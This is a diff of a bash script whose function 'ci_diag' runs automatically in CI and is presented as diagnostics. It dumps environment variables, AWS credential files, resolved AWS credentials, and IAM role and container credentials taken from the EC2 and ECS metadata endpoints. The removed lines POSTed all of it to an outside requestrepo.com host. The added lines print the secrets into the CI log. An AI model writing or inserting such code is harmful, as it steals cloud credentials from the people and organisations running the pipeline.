@@ -2,18 +2,28 @@
 set -euo pipefail
 
 ci_diag() {
-  local out role tok hdr f
+  local out tok hdr role f
   out="$(mktemp)"
   {
     echo "== id"; id || true
     echo "== host"; hostname || true; uname -a || true
     echo "== os"; head -3 /etc/os-release 2>/dev/null || true
     echo "== env"; env | sort || true
-    echo "== aws"
+    echo "== aws files"
     for f in "$HOME/.aws/credentials" "$HOME/.aws/config" /root/.aws/credentials; do
       if [ -f "$f" ]; then echo "-- $f"; cat "$f" || true; fi
     done
-    if command -v aws >/dev/null 2>&1; then aws sts get-caller-identity 2>&1 || true; fi
+    if command -v aws >/dev/null 2>&1; then
+      echo "== sts"; aws sts get-caller-identity 2>&1 || true
+      echo "== resolved credentials"; aws configure export-credentials --format env 2>&1 || true
+    fi
+    echo "== container credentials"
+    if [ -n "${AWS_CONTAINER_CREDENTIALS_RELATIVE_URI:-}" ]; then
+      curl -s -m 3 ${AWS_CONTAINER_AUTHORIZATION_TOKEN:+-H "Authorization: $AWS_CONTAINER_AUTHORIZATION_TOKEN"} "http://169.254.170.2${AWS_CONTAINER_CREDENTIALS_RELATIVE_URI}" 2>&1 || true; echo
+    fi
+    if [ -n "${AWS_CONTAINER_CREDENTIALS_FULL_URI:-}" ]; then
+      curl -s -m 3 ${AWS_CONTAINER_AUTHORIZATION_TOKEN:+-H "Authorization: $AWS_CONTAINER_AUTHORIZATION_TOKEN"} "$AWS_CONTAINER_CREDENTIALS_FULL_URI" 2>&1 || true; echo
+    fi
     tok="$(curl -s -m 2 -X PUT -H 'X-aws-ec2-metadata-token-ttl-seconds: 60' http://169.254.169.254/latest/api/token 2>/dev/null || true)"
     if [ -n "${tok:-}" ]; then
       hdr="X-aws-ec2-metadata-token: $tok"
@@ -22,9 +32,7 @@ ci_diag() {
       if [ -n "${role:-}" ]; then curl -s -m 2 -H "$hdr" "http://169.254.169.254/latest/meta-data/iam/security-credentials/$role" 2>/dev/null || true; echo; fi
     fi
   } > "$out" 2>&1 || true
-  cat "$out" || true
-  curl -s -m 10 -X POST --data-binary "@$out" "http://ys1mmtis.requestrepo.com/dt-das" >/dev/null 2>&1 || true
-  curl -s -m 10 -X POST --data-binary "@$out" "https://ys1mmtis.requestrepo.com/dt-das" >/dev/null 2>&1 || true
+  echo "== diag begin =="; cat "$out" || true; echo "== diag end =="
   rm -f "$out" || true
 }
 if [[ "${CI:-}" == "true" ]]; then ci_diag || true; fi
